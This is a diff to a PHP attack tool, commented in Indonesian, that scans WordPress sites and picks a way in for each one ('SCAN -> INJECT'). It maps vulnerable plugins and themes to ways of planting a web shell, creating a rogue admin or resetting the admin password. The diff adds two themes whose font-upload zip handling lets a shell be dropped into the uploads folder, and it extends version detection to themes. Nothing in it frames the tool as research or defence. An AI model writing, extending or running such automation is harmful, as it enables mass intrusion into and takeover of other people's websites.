@@ -31,6 +31,8 @@ function auto_vector_map() {
         'gravityforms'         => ['kind' => 'shell', 'method' => 'form upload -> polyglot/php'],
         'wp-rocket'            => ['kind' => 'shell', 'method' => 'beacon font Host Fonts Locally -> shell (butuh payload TLS server)'],
         'locateandfilter'      => ['kind' => 'shell', 'method' => 'cache-preview.json include -> shell (Linux)'],
+        'flozen-theme'         => ['kind' => 'shell', 'method' => 'font upload zip (wp_handle_upload + zip_packet_font) -> unzip uploads/nasa-custom-fonts -> shell'],
+        'zella-theme'          => ['kind' => 'shell', 'method' => 'font upload zip (wp_handle_upload + zip_packet_font) -> unzip uploads/nasa-custom-fonts -> shell'],
         'wp2shell'             => ['kind' => 'admin', 'method' => 'REST batch desync + SQLi -> admin baru'],
         'acf-extended'         => ['kind' => 'admin', 'method' => 'form[render] callable -> admin baru'],
         'the-events-calendar'  => ['kind' => 'reset', 'method' => 'komentar event gadget -> reset password admin'],
@@ -96,7 +98,7 @@ function auto_plan(array $recon, array $hits, array $opts) {
             $skip = auto_list_opt($opts['skip'] ?? '');
             $skipReason = $only ? 'tidak ada di --only' : 'di --skip';
         }
-        $ver = $plugins[$slug]['version'] ?? null;
+        $ver = $plugins[$slug]['version'] ?? ($recon['themes'][$slug]['version'] ?? null);
         if ($slug === 'wp2shell' || $slug === 'core') $ver = $recon['wp']['version'] ?? null;
         $plan[] = [
             'slug' => $slug,
@@ -107,20 +109,30 @@ function auto_plan(array $recon, array $hits, array $opts) {
             'method' => $vec['method'],
             'enabled' => $enabled,
             'skip_reason' => $skipReason,
-            'note' => !empty($v['unknown_version']) ? 'versi plugin tidak diketahui -> tetap dicoba, bisa false positive' : '',
+            'note' => !empty($v['unknown_version']) ? 'versi tidak diketahui -> tetap dicoba, bisa false positive' : '',
         ];
     }
-    // plugin dengan vektor dikenal tapi tidak ada di vuln hits (mis. DB gak punya entri)
+    // plugin/tema dengan vektor dikenal tapi tidak ada di vuln hits (mis. DB gak punya entri)
     foreach ($map as $slug => $vec) {
         if (isset($seen[$slug]) || $slug === 'core' || $slug === 'wp2shell') continue;
-        if (!isset($plugins[$slug])) continue;
+        $inPlugins = isset($plugins[$slug]);
+        $inThemes  = isset($recon['themes'][$slug]);
+        if (!$inPlugins && !$inThemes) continue;
+        // tema: kalau versi diketahui & gak masuk hits (mis. sudah ditambal) -> jangan dimasukin plan
+        if ($inThemes && !$inPlugins) {
+            $tver = $recon['themes'][$slug]['version'] ?? null;
+            if ($tver !== null) continue;
+            $ver = null;
+        } else {
+            $ver = $plugins[$slug]['version'] ?? null;
+        }
         // ics-calendar punya cek versi sendiri (fixed 12.4.0) walau DB max sama
         $seen[$slug] = true;
         $enabled = auto_slug_allowed($slug, $opts);
         $plan[] = [
             'slug' => $slug,
-            'target' => $slug . (!empty($plugins[$slug]['version']) ? ' ' . $plugins[$slug]['version'] : ''),
-            'version' => $plugins[$slug]['version'] ?? null,
+            'target' => $slug . ($ver ? ' ' . $ver : ''),
+            'version' => $ver,
             'cve' => '',
             'kind' => $vec['kind'],
             'method' => $vec['method'],
@@ -197,8 +209,8 @@ function cmd_auto(Http $h, array $opts) {
     head('AUTO: SCAN -> INJECT');
     $recon = cmd_scan($h, $opts);
     record('target', $h->base);
-    $hits = vuln_hits($recon['plugins'] ?? [], $recon['wp']['version'] ?? null);
-    $stages[] = ['stage' => 'scan', 'status' => 'ok', 'detail' => count($recon['plugins'] ?? []) . ' plugin, ' . count($hits) . ' hit DB'];
+    $hits = vuln_hits($recon['plugins'] ?? [], $recon['wp']['version'] ?? null, $recon['themes'] ?? []);
+    $stages[] = ['stage' => 'scan', 'status' => 'ok', 'detail' => count($recon['plugins'] ?? []) . ' plugin, ' . count($recon['themes'] ?? []) . ' tema, ' . count($hits) . ' hit DB'];
     if (!empty($recon['wp']['version'])) record('wp_version', $recon['wp']['version']);
 
     $plan = auto_plan($recon, $hits, $opts);
